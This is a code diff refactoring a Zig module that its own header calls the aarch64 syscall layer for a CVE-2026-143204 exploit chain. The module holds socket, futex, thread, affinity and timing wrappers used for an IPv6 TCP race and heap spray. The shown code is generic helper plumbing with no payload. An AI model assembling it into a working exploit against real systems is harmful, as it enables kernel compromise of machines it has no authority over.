@@ -1,8 +1,10 @@
-//! Raw aarch64 syscall layer for the CVE-2026-143204 chain.
+//! Thin aarch64 Linux syscall layer for the CVE-2026-143204 chain.
 //!
 //! Complements sys.zig with the socket / thread / futex / clock primitives
-//! the IPv6 TCP race and heap spray need.  Fallible wrappers return
-//! `SysError!T`; timeouts are `error.TimedOut`; absent values are optionals.
+//! the IPv6 TCP race and heap spray need.  Built on `std.os.linux` /
+//! `std.posix` wrappers (a raw syscall is kept only where the standard
+//! library offers no wrapper).  Fallible wrappers return `SysError!T`;
+//! timeouts are `error.TimedOut`; absent values are optionals.
 
 const std = @import("std");
 const linux = std.os.linux;
@@ -85,118 +87,123 @@ pub const POLLOUT: i16 = 0x4;
 pub const Timespec = extern struct { sec: i64, nsec: i64 };
 pub const RLimit = extern struct { cur: u64, max: u64 };
 
-// ---- raw wrappers --------------------------------------------------------
+// ---- wrappers ------------------------------------------------------------
 
 pub fn socket(domain: u32, ty: u32, proto: u32) SysError!i32 {
-    return @intCast(try errno.check(linux.syscall3(.socket, domain, ty, proto)));
+    return @intCast(try errno.check(linux.socket(domain, ty, proto)));
 }
 
 pub fn bind(fd: i32, addr: *const anyopaque, len: u32) SysError!void {
-    _ = try errno.check(linux.syscall3(.bind, @as(u32, @bitCast(fd)), @intFromPtr(addr), len));
+    _ = try errno.check(linux.bind(fd, @ptrCast(@alignCast(addr)), len));
 }
 
 pub fn listen(fd: i32, backlog: u32) SysError!void {
-    _ = try errno.check(linux.syscall2(.listen, @as(u32, @bitCast(fd)), backlog));
+    _ = try errno.check(linux.listen(fd, backlog));
 }
 
 pub fn accept4(fd: i32, flags: u32) SysError!i32 {
-    return @intCast(try errno.check(linux.syscall4(.accept4, @as(u32, @bitCast(fd)), 0, 0, flags)));
+    return @intCast(try errno.check(linux.accept4(fd, null, null, flags)));
 }
 
 pub fn connect(fd: i32, addr: *const anyopaque, len: u32) SysError!void {
-    _ = try errno.check(linux.syscall3(.connect, @as(u32, @bitCast(fd)), @intFromPtr(addr), len));
+    _ = try errno.check(linux.connect(fd, @ptrCast(@alignCast(addr)), len));
 }
 
 pub fn getsockname(fd: i32, addr: *anyopaque, len: *u32) SysError!void {
-    _ = try errno.check(linux.syscall3(.getsockname, @as(u32, @bitCast(fd)), @intFromPtr(addr), @intFromPtr(len)));
+    _ = try errno.check(linux.getsockname(fd, @ptrCast(@alignCast(addr)), len));
 }
 
 pub fn getsockopt(fd: i32, level: u32, opt: u32, val: *anyopaque, len: *u32) SysError!void {
-    _ = try errno.check(linux.syscall5(.getsockopt, @as(u32, @bitCast(fd)), level, opt, @intFromPtr(val), @intFromPtr(len)));
+    _ = try errno.check(linux.getsockopt(fd, @intCast(level), opt, @ptrCast(val), len));
 }
 
 pub fn setsockopt(fd: i32, level: u32, opt: u32, val: *const anyopaque, len: u32) SysError!void {
-    _ = try errno.check(linux.syscall5(.setsockopt, @as(u32, @bitCast(fd)), level, opt, @intFromPtr(val), len));
+    _ = try errno.check(linux.setsockopt(fd, @intCast(level), opt, @ptrCast(val), len));
 }
 
 pub fn sendto(fd: i32, buf: []const u8, flags: u32) SysError!usize {
-    return errno.check(linux.syscall6(.sendto, @as(u32, @bitCast(fd)), @intFromPtr(buf.ptr), buf.len, flags, 0, 0));
+    return errno.check(linux.sendto(fd, buf.ptr, buf.len, flags, null, 0));
 }
 
 pub fn recvfrom(fd: i32, buf: []u8, flags: u32) SysError!usize {
-    return errno.check(linux.syscall6(.recvfrom, @as(u32, @bitCast(fd)), @intFromPtr(buf.ptr), buf.len, flags, 0, 0));
+    return errno.check(linux.recvfrom(fd, buf.ptr, buf.len, flags, null, null));
 }
 
 pub fn getuid() u32 {
-    return @truncate(linux.syscall0(.getuid));
+    return linux.getuid();
 }
 
 pub fn getPipeSize(fd: i32) SysError!i32 {
-    const r = linux.syscall3(.fcntl, @as(u32, @bitCast(fd)), 1032, 0); // F_GETPIPE_SZ
-    return @intCast(try errno.check(r));
+    return @intCast(try errno.check(linux.fcntl(fd, 1032, 0))); // F_GETPIPE_SZ
 }
 
 pub fn setPipeSize(fd: i32, size: u32) SysError!i32 {
-    const r = linux.syscall3(.fcntl, @as(u32, @bitCast(fd)), 1031, size); // F_SETPIPE_SZ
-    return @intCast(try errno.check(r));
+    return @intCast(try errno.check(linux.fcntl(fd, 1031, size))); // F_SETPIPE_SZ
 }
 
 pub fn fionread(fd: i32) SysError!i32 {
     var v: i32 = 0;
-    _ = try errno.check(linux.syscall3(.ioctl, @as(u32, @bitCast(fd)), 0x541B, @intFromPtr(&v))); // FIONREAD
+    _ = try errno.check(linux.ioctl(fd, 0x541B, @intFromPtr(&v))); // FIONREAD
     return v;
 }
 
 pub fn getRlimit(resource: u32) SysError!RLimit {
-    var lim: RLimit = undefined;
-    _ = try errno.check(linux.syscall4(.prlimit64, 0, resource, 0, @intFromPtr(&lim)));
-    return lim;
+    var lim: linux.rlimit = undefined;
+    _ = try errno.check(linux.getrlimit(@enumFromInt(resource), &lim));
+    return .{ .cur = lim.cur, .max = lim.max };
 }
 
 pub fn setRlimit(resource: u32, lim: RLimit) SysError!void {
-    _ = try errno.check(linux.syscall4(.prlimit64, 0, resource, @intFromPtr(&lim), 0));
+    var rl = linux.rlimit{ .cur = lim.cur, .max = lim.max };
+    _ = try errno.check(linux.setrlimit(@enumFromInt(resource), &rl));
 }
 
 pub fn schedYield() void {
-    _ = linux.syscall0(.sched_yield);
+    _ = linux.sched_yield();
 }
 
 pub fn setAffinity(cpu: u32) SysError!void {
-    var mask: u64 = @as(u64, 1) << @intCast(cpu & 63);
-    _ = try errno.check(linux.syscall3(.sched_setaffinity, 0, @sizeOf(u64), @intFromPtr(&mask)));
+    var set: linux.cpu_set_t = @splat(0);
+    set[0] = @as(u64, 1) << @intCast(cpu & 63);
+    linux.sched_setaffinity(0, &set) catch return error.Unexpected;
 }
 
 pub fn getAffinity() SysError!u64 {
-    var mask: u64 = 0;
-    _ = try errno.check(linux.syscall3(.sched_getaffinity, 0, @sizeOf(u64), @intFromPtr(&mask)));
-    return mask;
+    const set = std.posix.sched_getaffinity(0) catch |err| switch (err) {
+        error.PermissionDenied => return error.PermissionDenied,
+        else => return error.Unexpected,
+    };
+    return set[0];
 }
 
 /// ppoll on a single fd.  `true` = ready, `false` = timeout.
 pub fn pollFd(fd: i32, events: i16, timeout_ms: i32) SysError!bool {
-    var pfd = PollFd{ .fd = fd, .events = events, .revents = 0 };
-    var ts = Timespec{
+    var pfds = [1]linux.pollfd{.{ .fd = fd, .events = events, .revents = 0 }};
+    var ts = linux.timespec{
         .sec = @divTrunc(@as(i64, timeout_ms), 1000),
         .nsec = @mod(@as(i64, timeout_ms), 1000) * 1_000_000,
     };
-    const r = try errno.check(linux.syscall5(.ppoll, @intFromPtr(&pfd), 1, @intFromPtr(&ts), 0, 8));
+    const r = try errno.check(linux.ppoll(&pfds, 1, &ts, null));
     return r > 0;
 }
 
+const FUTEX_WAIT_OP: linux.FUTEX_OP = .{ .cmd = .WAIT, .private = true };
+const FUTEX_WAKE_OP: linux.FUTEX_OP = .{ .cmd = .WAKE, .private = true };
+
 /// futex wait; timeout is 10 ms, matching the reference helper.
 pub fn futexWait(word: *u32, expected: u32) void {
-    var ts = Timespec{ .sec = 0, .nsec = 10_000_000 };
-    _ = linux.syscall6(.futex, @intFromPtr(word), 128, expected, @intFromPtr(&ts), 0, 0);
+    var ts = linux.timespec{ .sec = 0, .nsec = 10_000_000 };
+    _ = linux.futex(@ptrCast(word), FUTEX_WAIT_OP, expected, .{ .timeout = &ts }, null, 0);
 }
 
 pub fn futexWake(word: *u32) void {
-    _ = linux.syscall6(.futex, @intFromPtr(word), 129, 0x7fffffff, 0, 0, 0);
+    _ = linux.futex(@ptrCast(word), FUTEX_WAKE_OP, 0x7fffffff, .{ .val2 = 0 }, null, 0);
 }
 
 /// Block until `word` changes (no timeout: no periodic timer wakeups).
 /// May return early on EINTR/EAGAIN; callers loop.
 pub fn futexWaitInfinite(word: *u32, expected: u32) void {
-    _ = linux.syscall6(.futex, @intFromPtr(word), 128, expected, 0, 0, 0);
+    _ = linux.futex(@ptrCast(word), FUTEX_WAIT_OP, expected, .{ .timeout = null }, null, 0);
 }
 
 // ---- threads -------------------------------------------------------------
@@ -223,6 +230,11 @@ pub const Thread = struct {
     ctid: *i32,
 };
 
+fn unmapRaw(addr: usize, size: usize) void {
+    const p: [*]align(std.heap.page_size_min) u8 = @ptrFromInt(addr);
+    std.posix.munmap(p[0..size]);
+}
+
 /// Spawn a thread running `func(arg)`.  The caller must `join` the handle
 /// before the thread's argument structure goes out of scope.
 pub fn spawn(func: *const fn (usize) callconv(.c) u8, arg: usize) SysError!Thread {
@@ -242,7 +254,7 @@ pub fn spawn(func: *const fn (usize) callconv(.c) u8, arg: usize) SysError!Threa
     ctid.* = 1;
     const r = linux.clone(func, stack_addr + THREAD_STACK, THREAD_FLAGS, arg, null, 0, ctid);
     const tid = errno.check(r) catch |err| {
-        _ = linux.syscall2(.munmap, stack_addr, THREAD_STACK);
+        unmapRaw(stack_addr, THREAD_STACK);
         return err;
     };
     return .{ .tid = @intCast(tid), .stack = base, .size = THREAD_STACK, .ctid = ctid };
@@ -264,7 +276,7 @@ pub fn join(t: Thread, timeout_ms: i64) JoinError!void {
         if (nowMs() >= deadline) return error.Timeout;
         futexWait(w, @intCast(cur));
     }
-    _ = linux.syscall2(.munmap, @intFromPtr(t.stack), t.size);
+    unmapRaw(@intFromPtr(t.stack), t.size);
 }
 
 // ---- tiny atomics helpers ------------------------------------------------
@@ -280,8 +292,8 @@ pub fn store32(p: *u32, v: u32) void {
 pub var deadline_ms: ?i64 = null;
 
 pub fn nowMs() i64 {
-    var ts: Timespec = undefined;
-    _ = linux.syscall2(.clock_gettime, 1, @intFromPtr(&ts));
+    var ts: linux.timespec = undefined;
+    _ = linux.clock_gettime(.MONOTONIC, &ts);
     return @as(i64, @intCast(ts.sec)) * 1000 + @divTrunc(@as(i64, @intCast(ts.nsec)), 1_000_000);
 }
 
@@ -302,8 +314,8 @@ fn readCntvct() u64 {
 }
 
 fn slowNowNs() u64 {
-    var ts: Timespec = undefined;
-    _ = linux.syscall2(.clock_gettime, 1, @intFromPtr(&ts));
+    var ts: linux.timespec = undefined;
+    _ = linux.clock_gettime(.MONOTONIC, &ts);
     return @as(u64, @intCast(ts.sec)) * 1_000_000_000 + @as(u64, @intCast(ts.nsec));
 }
 
@@ -311,8 +323,8 @@ fn slowNowNs() u64 {
 pub fn initFastClock() void {
     const t0 = readCntvct();
     const n0 = slowNowNs();
-    var ts = Timespec{ .sec = 0, .nsec = 20_000_000 };
-    _ = linux.syscall2(.nanosleep, @intFromPtr(&ts), 0);
+    var ts = linux.timespec{ .sec = 0, .nsec = 20_000_000 };
+    _ = linux.nanosleep(&ts, null);
     const t1 = readCntvct();
     const n1 = slowNowNs();
     const dt = t1 -% t0;
